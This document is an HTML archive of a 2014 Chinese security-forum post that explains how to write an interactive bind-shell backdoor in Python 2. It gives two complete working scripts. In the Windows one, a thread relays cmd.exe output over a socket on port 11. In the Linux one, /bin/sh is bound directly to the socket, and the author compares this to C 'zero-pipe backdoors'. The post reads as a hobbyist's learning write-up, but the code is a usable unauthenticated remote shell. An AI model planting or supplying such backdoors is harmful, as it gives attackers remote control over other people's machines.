@@ -1,0 +1,210 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>py正向连接cmdshell 解决篇+代码</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>py正向连接cmdshell 解决篇+代码</h1>
+
+<div class="meta">
+
+作者：ph12h0n
+
+<br>
+
+发布时间：2014-04-11 17:15:38
+
+<br>
+
+浏览：5465
+
+&nbsp;&nbsp;
+
+评论：26
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">py正向连接cmdshell 解决篇+代码</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2014-04-11 17:15:38</span>
+<span class="meta_comments"><a href="articles-26407.html#comments">26</a></span>
+                        <span class="meta_author"><a href="members-profile-6566.html" title="ph12h0n" rel="author" class="article-meta-data"><i class="fa fa-user"></i>ph12h0n</a></span>
+                        <span class="meta_eyes">5465</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+之前提了一个问题：<a href="https://www.t00ls.com/viewthread.php?tid=26398" target="_blank">https://www.t00ls.com/viewthread.php?tid=26398</a>，承蒙大家的关注，我后来想一想，暂时没有太好的解决方案，只能退而求其次，用多线程来解决read阻塞的问题。<br>
+关于交互式正向连接shell，有几个点需要注意<br>
+<br>
+<strong>1.不管在linux还是windows下，想要做到交互式，就只能开启一个shell。不能够每次接收到命令就再开启一个shell进程，然后执行，这样做的效果和os.system('命令')类似，就不用搞这么复杂了。</strong><br>
+<strong>2.windows下cmd.exe /K参数是保持cmd不结束，/c参数是执行完后就结束，注意区别。</strong><br>
+<br>
+我之前的想法是，python首先新建一个socket监听端口等待连接。客户端连接上以后，就开启一个shell进程，然后把进程的标准输入输出错误（stdin、stdout、stderr）都重定向到管道中，通过管道和python程序连接，py中的subprocess库已为我们封装好了这个功能，我们不用自己再新建管道了。<br>
+然后进入一个循环，每次读取一下socket中数据，然后写入stdin中，通过管道传输给shell，shell执行完后，我用stdout.read()将结果读取到，再send给客户端。<br>
+<br>
+想法很单纯很美妙，但实践起来就出问题了。python中read不是异步的，只有读取指定字节或读取到EOF才会返回结果。如果没有EOF那么read就一直读，程序阻塞在这里，于是表现出来就是卡死了。我nc中输入dir，什么返回都没有。只要把python关掉，那边才会返回一个结果。<br>
+所以，解决思路有四：<br>
+<strong>1.如果能知道shell向管道里写入了多少字节数据，我read(n)读取这个字节数据即可</strong><br>
+<strong>2.如果有异步的read函数，调用也能解决问题</strong><br>
+<strong>3.实在没办法，可以另开启一个线程，专门读取管道中的数据</strong><br>
+<strong>4.不使用管道，直接把shell的输入输出定向到socket中。不过在windows下使用总报错，后面再讲。</strong><br>
+<br>
+思路1、2，我是没想到好办法的。没办法知道管道内数据的大小，没找到异步read函数。<br>
+我用思路3写出了windows下的正向连接cmdshell：<div id="code0"><pre><code class="py">from socket import *<br>
+import subprocess<br>
+import os, threading<br>
+<br>
+def send(talk, proc):<br>
+&nbsp; &nbsp; &nbsp; &nbsp; import time<br>
+&nbsp; &nbsp; &nbsp; &nbsp; while True:<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; msg = proc.stdout.readline()<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; talk.send(msg)<br>
+<br>
+if __name__ == "__main__":<br>
+&nbsp; &nbsp; &nbsp; &nbsp; server=socket(AF_INET,SOCK_STREAM)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; server.bind(('0.0.0.0',11))<br>
+&nbsp; &nbsp; &nbsp; &nbsp; server.listen(5)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print 'waiting for connect'<br>
+&nbsp; &nbsp; &nbsp; &nbsp; talk, addr = server.accept()<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print 'connect from',addr<br>
+&nbsp; &nbsp; &nbsp; &nbsp; proc = subprocess.Popen('cmd.exe /K', stdin=subprocess.PIPE, <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; stdout=subprocess.PIPE, stderr=subprocess.PIPE, shell=True)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; t = threading.Thread(target = send, args = (talk, proc))<br>
+&nbsp; &nbsp; &nbsp; &nbsp; t.setDaemon(True)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; t.start()<br>
+&nbsp; &nbsp; &nbsp; &nbsp; while True:<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; cmd=talk.recv(1024)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; proc.stdin.write(cmd)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; proc.stdin.flush()<br>
+&nbsp; &nbsp; &nbsp; &nbsp; server.close()</code></pre></div>测试可用，是交互式的：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1404/140411170600b2097bb4836095.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1404/140411170600b2097bb4836095.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1404/1404111706797ab0a14d72c342.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1404/1404111706797ab0a14d72c342.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+用了多线程，开启了一个新线程，这个线程专门从stdout中read数据，即使阻塞也不会影响主线程的socket过程。<br>
+<br>
+我用思路4写了一个linux版本，可以完美使用：<div id="code1"><pre><code class="py">from socket import *<br>
+import subprocess<br>
+import os, threading, sys, time<br>
+<br>
+if __name__ == "__main__":<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;server=socket(AF_INET,SOCK_STREAM)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;server.bind(('0.0.0.0',11))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;server.listen(5)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print 'waiting for connect'<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;talk, addr = server.accept()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print 'connect from',addr<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;proc = subprocess.Popen(["/bin/sh","-i"], stdin=talk,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; stdout=talk, stderr=talk, shell=True)</code></pre></div>效果：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1404/140411171182371a34b1758699.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1404/140411171182371a34b1758699.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+直接在popen的时候，将新建进程的stdin、stdout、stderr都重定向到socket中。这样就可以不使用管道通信了。这也是C语言下零管道后门的原理。<br>
+但不知道为什么，我写了一个windows版本，总是报错：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1404/1404111713317d35f1799c1e38.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1404/1404111713317d35f1799c1e38.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+不太能理解，windows版本就把/bin/sh替换成cmd.exe，但就出这个错。<br>
+以上是我对python下正向连接shell的分析，希望能帮到同样有困惑的人，其中纰漏与错误，能得到各位的斧正！</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/65/66_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6566.html"><span>ph12h0n</span></a><span class="posts">40篇文章</span><span class="posts">338篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                        <a href="http://weibo.com/101yx" target="_blank"></a><li><a href="http://weibo.com/101yx" target="_blank"><img src="/images/share/ico_qqweibo.png" alt="http://weibo.com/101yx" style="vertical-align:text-top;"></a></li>        </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
